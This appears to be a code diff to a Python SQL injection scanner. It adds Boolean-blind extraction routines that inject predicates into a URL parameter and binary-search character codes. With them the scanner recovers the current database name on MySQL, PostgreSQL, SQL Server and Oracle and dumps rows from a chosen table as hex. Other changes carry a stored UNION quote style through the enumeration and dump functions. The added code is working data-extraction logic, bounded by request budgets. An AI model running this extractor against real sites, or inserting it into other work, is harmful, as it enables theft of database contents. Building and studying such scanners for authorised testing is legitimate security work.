@@ -1359,13 +1359,15 @@ def _decode_mysql_hex_list(raw: str, limit: int) -> tuple[str, ...]:
 def _verify_mysql_union_columns(
     url: str, parameter: str, selected: str, context: SqlParameterContext, union_columns: int,
     request: Callable[[str], ScannerObservation], report: Callable[[str, int, ScannerObservation], None],
+    *, quote_style: str | None = None,
 ) -> tuple[int, ...]:
     """Reconfirm UNION width and rediscover rendered columns with repeatable canaries."""
     if not isinstance(union_columns, int) or isinstance(union_columns, bool) or not 1 <= union_columns <= MAX_UNION_COLUMNS:
         raise ValueError("UNION column count is outside the supported bound.")
     markers = (_MARKER, *(f"SWARM_UCOL_{index:02d}_7F3A91" for index in range(2, union_columns + 1)))
     payload = _mysql_metadata_union_value(
-        selected, context, tuple(f"'{marker}'" for marker in markers), union_columns
+        selected, context, tuple(f"'{marker}'" for marker in markers), union_columns,
+        quote_style=quote_style or _mysql_default_quote_style(context),
     )
     visible_sets = []
     observations = []
@@ -1386,8 +1388,8 @@ def _verify_mysql_union_columns(
 
 def enumerate_mysql_metadata(
     url: str, parameter: str, request: Callable[[str], ScannerObservation], *,
-    union_columns: int | None = None, database_name: str | None = None,
-    table_name: str | None = None,
+    union_columns: int | None = None, union_quote_style: str | None = None,
+    database_name: str | None = None, table_name: str | None = None,
     payload_callback: Callable[[str, str, int, int], None] | None = None,
     probe_callback: Callable[[dict], None] | None = None,
     include_schemas: bool = True, include_tables: bool = True,
@@ -1427,7 +1429,9 @@ def enumerate_mysql_metadata(
                 "failure_reason": failure_reason[:240],
             })
 
-    quote_style = _mysql_default_quote_style(context)
+    quote_style = union_quote_style or _mysql_default_quote_style(context)
+    if quote_style not in {"single", "double", "numeric"}:
+        raise ValueError("Persisted UNION quote style is invalid.")
     visible_columns = (0,)
     boolean_mode = union_columns is None and bool(boolean_true_suffix and boolean_false_suffix)
     if union_columns is None and not boolean_mode:
@@ -1446,7 +1450,7 @@ def enumerate_mysql_metadata(
             raise ValueError("No repeatable UNION query result was verified; metadata enumeration is inconclusive.")
         visible_columns = _verify_mysql_union_columns(
             url, parameter, selected, context, union_columns,
-            request, report,
+            request, report, quote_style=quote_style,
         )
     result_column = visible_columns[0]
 
@@ -1664,10 +1668,242 @@ def enumerate_mysql_metadata(
     )
 
 
+def _mysql_boolean_scalar_extractor(
+    url: str, parameter: str, selected: str, context: SqlParameterContext,
+    request: Callable[[str], ScannerObservation],
+    report: Callable[[str, int, ScannerObservation], None],
+    baseline: ScannerObservation, true_suffix: str | None, false_suffix: str | None,
+    *, request_budget: int,
+) -> Callable[[str, int], str]:
+    """Build a repeatable MySQL Boolean oracle for one bounded scalar extraction."""
+    if not isinstance(true_suffix, str) or not isinstance(false_suffix, str):
+        raise ValueError("Boolean extraction syntax is missing.")
+    allowed = {(yes, no) for _name, yes, no in _boolean_pairs(context, "mysql")}
+    if (true_suffix, false_suffix) not in allowed:
+        raise ValueError("Boolean extraction syntax does not match the assessed predicate pair.")
+    literal = next((value for value in ("'1'='1", '"1"="1', "CAST(1 AS SIGNED)=1", "(SELECT 1)=1", "1=1") if value in true_suffix), None)
+    if literal is None:
+        raise ValueError("Verified Boolean syntax cannot accept scalar predicates.")
+    baseline_hash = _digest(baseline, selected, selected)
+    control_hashes = []
+    requests_used = 0
+    for suffix in (true_suffix, true_suffix, false_suffix, false_suffix):
+        candidate = selected + suffix
+        observation = request(_make_url(url, parameter, candidate))
+        requests_used += 1
+        report(candidate, requests_used, observation)
+        if observation.status_code != baseline.status_code or _body_has_sql_error(
+            observation.body.decode("utf-8", errors="replace")
+        ):
+            raise ValueError("Boolean response classes failed fresh worker-side verification.")
+        control_hashes.append(_digest(observation, selected, candidate))
+    if (
+        control_hashes[0] != baseline_hash or control_hashes[1] != baseline_hash
+        or control_hashes[2] != control_hashes[3] or control_hashes[2] == baseline_hash
+    ):
+        raise ValueError("Boolean response classes failed fresh worker-side verification.")
+    false_hash = control_hashes[2]
+
+    def predicate_result(predicate: str) -> bool | None:
+        nonlocal requests_used
+        if requests_used >= request_budget:
+            raise ValueError("Boolean dump request budget exhausted.")
+        suffix = true_suffix.replace(literal, f"({predicate})", 1) + "-- "
+        candidate = selected + suffix
+        observation = request(_make_url(url, parameter, candidate))
+        requests_used += 1
+        report(candidate, requests_used, observation)
+        if observation.status_code != baseline.status_code or _body_has_sql_error(
+            observation.body.decode("utf-8", errors="replace")
+        ):
+            return None
+        digest = _digest(observation, selected, candidate)
+        if digest == baseline_hash:
+            return True
+        if digest == false_hash:
+            return False
+        return None
+
+    def twice(predicate: str) -> bool:
+        first, second = predicate_result(predicate), predicate_result(predicate)
+        if first is None or first != second:
+            raise ValueError("Boolean dump predicate was not repeatable.")
+        return first
+
+    def extract(expression: str, max_length: int) -> str:
+        low, high = 0, max_length
+        while low < high:
+            middle = (low + high) // 2
+            if twice(f"LENGTH(COALESCE(({expression}),''))>{middle}"):
+                low = middle + 1
+            else:
+                high = middle
+        if low == max_length and twice(f"LENGTH(COALESCE(({expression}),''))>{max_length}"):
+            raise ValueError("Boolean dump row exceeded the encoded-length limit.")
+        chars = []
+        for position in range(1, low + 1):
+            char_expr = f"ASCII(SUBSTRING(COALESCE(({expression}),''),{position},1))"
+            lo, hi = 48, 102
+            while lo < hi:
+                middle = (lo + hi) // 2
+                if twice(f"({char_expr})>{middle}"):
+                    lo = middle + 1
+                else:
+                    hi = middle
+            if not (48 <= lo <= 57 or 65 <= lo <= 70 or 97 <= lo <= 102):
+                raise ValueError("Boolean dump returned a non-hexadecimal character.")
+            chars.append(chr(lo))
+        return "".join(chars)
+
+    return extract
+
+
+def _generic_boolean_scalar_extractor(
+    url: str, parameter: str, selected: str, context: SqlParameterContext,
+    request: Callable[[str], ScannerObservation],
+    report: Callable[[str, int, ScannerObservation], None],
+    baseline: ScannerObservation, true_suffix: str, false_suffix: str,
+    *, request_budget: int = 1200,
+) -> tuple[Callable[[str], bool], Callable[[str, int, str, str], str]]:
+    """Create a dialect-agnostic Boolean oracle and bounded scalar reader."""
+    allowed = {(yes, no) for _name, yes, no in _boolean_pairs(context, None)}
+    if (true_suffix, false_suffix) not in allowed:
+        raise ValueError("Persisted Boolean syntax is not a supported generic predicate pair.")
+    literal = next((value for value in ("'1'='1", '"1"="1', "1=1") if value in true_suffix), None)
+    if literal is None:
+        raise ValueError("Persisted Boolean syntax cannot accept generic scalar predicates.")
+    true_hash = _digest(baseline, selected, selected)
+    control_hashes = []
+    used = 0
+    for suffix in (true_suffix, true_suffix, false_suffix, false_suffix):
+        candidate = selected + suffix
+        observed = request(_make_url(url, parameter, candidate))
+        used += 1
+        report(candidate, used, observed)
+        if observed.status_code != baseline.status_code or _body_has_sql_error(
+            observed.body.decode("utf-8", errors="replace")
+        ):
+            raise ValueError("Boolean oracle did not pass fresh response verification.")
+        control_hashes.append(_digest(observed, selected, candidate))
+    if (
+        control_hashes[0] != true_hash or control_hashes[1] != true_hash
+        or control_hashes[2] != control_hashes[3] or control_hashes[2] == true_hash
+    ):
+        raise ValueError("Boolean oracle response classes were not repeatable.")
+    false_hash = control_hashes[2]
+
+    def predicate_twice(predicate: str) -> bool:
+        nonlocal used
+        outcomes = []
+        for _ in range(2):
+            if used >= request_budget:
+                raise ValueError("Boolean metadata request budget exhausted.")
+            candidate = selected + true_suffix.replace(literal, f"({predicate})", 1) + "-- "
+            observed = request(_make_url(url, parameter, candidate))
+            used += 1
+            report(candidate, used, observed)
+            if observed.status_code != baseline.status_code or _body_has_sql_error(
+                observed.body.decode("utf-8", errors="replace")
+            ):
+                raise ValueError("Boolean scalar predicate was rejected by the DBMS.")
+            digest = _digest(observed, selected, candidate)
+            outcomes.append(True if digest == true_hash else False if digest == false_hash else None)
+        if outcomes[0] is None or outcomes[0] != outcomes[1]:
+            raise ValueError("Boolean scalar predicate was not repeatable.")
+        return bool(outcomes[0])
+
+    def extract(expression: str, max_length: int, length_function: str, substring_function: str) -> str:
+        if length_function not in {"LENGTH", "LEN"} or substring_function not in {"SUBSTRING", "SUBSTR"}:
+            raise ValueError("Unsupported Boolean metadata dialect functions.")
+        length_expr = f"{length_function}(COALESCE(({expression}),''))"
+        low, high = 0, max_length
+        while low < high:
+            middle = (low + high) // 2
+            if predicate_twice(f"{length_expr}>{middle}"):
+                low = middle + 1
+            else:
+                high = middle
+        if low == max_length and predicate_twice(f"{length_expr}>{max_length}"):
+            raise ValueError("Boolean metadata scalar exceeded its length bound.")
+        output = []
+        for position in range(1, low + 1):
+            char_expr = f"ASCII({substring_function}(COALESCE(({expression}),''),{position},1))"
+            lo, hi = 32, 126
+            while lo < hi:
+                middle = (lo + hi) // 2
+                if predicate_twice(f"{char_expr}>{middle}"):
+                    lo = middle + 1
+                else:
+                    hi = middle
+            if predicate_twice(f"{char_expr}<32") or predicate_twice(f"{char_expr}>126"):
+                raise ValueError("Boolean metadata contained unsupported non-printable characters.")
+            output.append(chr(lo))
+        return "".join(output)
+
+    return predicate_twice, extract
+
+
+def enumerate_boolean_current_database(
+    url: str, parameter: str, request: Callable[[str], ScannerObservation], *,
+    baseline: ScannerObservation, boolean_true_suffix: str, boolean_false_suffix: str,
+    probe_callback: Callable[[dict], None] | None = None,
+) -> MySQLMetadataResult:
+    """Identify a supported DBMS profile using Boolean predicates and recover its current database name."""
+    pairs = parse_qsl(urlsplit(url).query, keep_blank_values=True, max_num_fields=256)
+    selected = next((value for name, value in pairs if name == parameter), None)
+    if selected is None:
+        raise ValueError("Selected parameter is absent from URL.")
+    context = classify_parameter_context(parameter, selected)
+
+    def report(value: str, repetition: int, observation: ScannerObservation) -> None:
+        if probe_callback is not None:
+            outcome, failure_reason, _has_error = _probe_characteristics(observation, value)
+            probe_callback({
+                "phase": "probe", "technique": "enumeration", "repetition": repetition,
+                "status": observation.status_code, "duration_ms": observation.duration_ms,
+                "response_bytes": observation.response_bytes, "outcome": outcome,
+                "failure_reason": failure_reason[:240],
+            })
+
+    predicate, extract = _generic_boolean_scalar_extractor(
+        url, parameter, selected, context, request, report, baseline,
+        boolean_true_suffix, boolean_false_suffix,
+    )
+    profiles = (
+        ("mysql", "DATABASE()", "LENGTH", "SUBSTRING"),
+        ("postgresql", "current_database()", "LENGTH", "SUBSTRING"),
+        ("microsoft_sql_server", "DB_NAME()", "LEN", "SUBSTRING"),
+        ("oracle", "SYS_CONTEXT('USERENV','DB_NAME')", "LENGTH", "SUBSTR"),
+    )
+    for dbms, expression, length_function, substring_function in profiles:
+        try:
+            length_expr = f"{length_function}(COALESCE(({expression}),''))"
+            if not predicate(f"{length_expr}>=0") or predicate(f"{length_expr}<0"):
+                continue
+            database_name = extract(expression, 128, length_function, substring_function)
+            if not database_name or len(database_name.encode("utf-8")) > 64:
+                continue
+            if any(ord(char) < 32 for char in database_name):
+                continue
+            return MySQLMetadataResult(
+                database_name=database_name, schemas=(database_name,), tables=(),
+                columns=(), evidence=(
+                    {"source": "current-database scalar", "dbms_profile": dbms},
+                ), extraction_mode=f"boolean-{dbms}",
+            )
+        except ValueError:
+            continue
+    raise ValueError(
+        "Boolean SQLi is confirmed, but no supported DBMS current-database expression passed repeatable Boolean verification."
+    )
+
+
 def dump_mysql_table_data(
     url: str, parameter: str, request: Callable[[str], ScannerObservation], *,
     database_name: str, table_name: str, columns: tuple[str, ...],
-    union_columns: int | None = None, max_rows: int = 50,
+    union_columns: int | None = None, union_quote_style: str | None = None,
+    boolean_true_suffix: str | None = None, boolean_false_suffix: str | None = None,
+    baseline: ScannerObservation | None = None, max_rows: int = 50,
     payload_callback: Callable[[str, str, int, int], None] | None = None,
     probe_callback: Callable[[dict], None] | None = None,
 ) -> tuple[tuple[str, ...], ...]:
@@ -1703,12 +1939,14 @@ def dump_mysql_table_data(
                 "failure_reason": failure_reason[:240],
             })
 
-    quote_style = _mysql_default_quote_style(context)
+    quote_style = union_quote_style or _mysql_default_quote_style(context)
+    boolean_mode = union_columns is None and bool(boolean_true_suffix and boolean_false_suffix)
     if union_columns is not None:
         visible_columns = _verify_mysql_union_columns(
-            url, parameter, selected, context, union_columns, request, report
+            url, parameter, selected, context, union_columns, request, report,
+            quote_style=quote_style,
         )
-    else:
+    elif not boolean_mode:
         shape = _discover_mysql_union_shape(
             selected, context,
             lambda value: request(_make_url(url, parameter, value)),
@@ -1717,11 +1955,16 @@ def dump_mysql_table_data(
         if shape is None:
             raise ValueError("No repeatable UNION query result was verified.")
         union_columns, visible_columns, quote_style = shape
-    if not isinstance(union_columns, int) or isinstance(union_columns, bool) or not 1 <= union_columns <= MAX_UNION_COLUMNS:
+    else:
+        visible_columns = ()
+    if not boolean_mode and (
+        not isinstance(union_columns, int) or isinstance(union_columns, bool)
+        or not 1 <= union_columns <= MAX_UNION_COLUMNS
+    ):
         raise ValueError("No repeatable UNION query result was verified.")
-    if not visible_columns:
+    if not boolean_mode and not visible_columns:
         raise ValueError("No rendered UNION result column was verified.")
-    result_column = visible_columns[0]
+    result_column = visible_columns[0] if visible_columns else 0
 
     def ident(name: str) -> str:
         return chr(96) + name.replace(chr(96), chr(96) * 2) + chr(96)
@@ -1730,6 +1973,37 @@ def dump_mysql_table_data(
         f"COALESCE(CAST({ident(name)} AS CHAR),'[NULL]')" for name in columns
     )
     table_ref = f"{ident(database_name)}.{ident(table_name)}"
+    if boolean_mode:
+        if baseline is None:
+            raise ValueError("Boolean-blind data extraction requires a fresh response baseline.")
+        extractor = _mysql_boolean_scalar_extractor(
+            url, parameter, selected, context, request, report,
+            baseline, boolean_true_suffix, boolean_false_suffix,
+            request_budget=32000,
+        )
+        # Boolean extraction is slower than UNION. Bound it to ten rows and
+        # 256 hex characters per row (127 decoded bytes plus a row marker).
+        rows = []
+        for offset in range(min(max_rows, 10)):
+            expression = (
+                f"CASE WHEN EXISTS(SELECT 1 FROM {table_ref} LIMIT {offset},1) "
+                "THEN CONCAT('1',HEX(CONCAT_WS(0x1f,"
+                + ",".join(f"COALESCE(CAST({ident(name)} AS CHAR),'[NULL]')" for name in columns)
+                + f"))) ELSE '0' END"
+            )
+            encoded = extractor(expression, max_length=256)
+            if encoded == "0":
+                break
+            if not encoded.startswith("1") or not re.fullmatch(r"(?:[0-9a-fA-F]{2})+", encoded[1:]):
+                raise ValueError("Boolean dump returned malformed hexadecimal row data.")
+            try:
+                fields = bytes.fromhex(encoded[1:]).decode("utf-8").split("\x1f")
+            except (ValueError, UnicodeDecodeError) as exc:
+                raise ValueError("Boolean dump row could not be decoded safely.") from exc
+            if len(fields) != len(columns) or any(len(field) > 4096 for field in fields):
+                raise ValueError("Boolean dump row shape or field size was invalid.")
+            rows.append(tuple(fields))
+        return tuple(rows)
     rows = []
     for offset in range(max_rows):
         expression = (
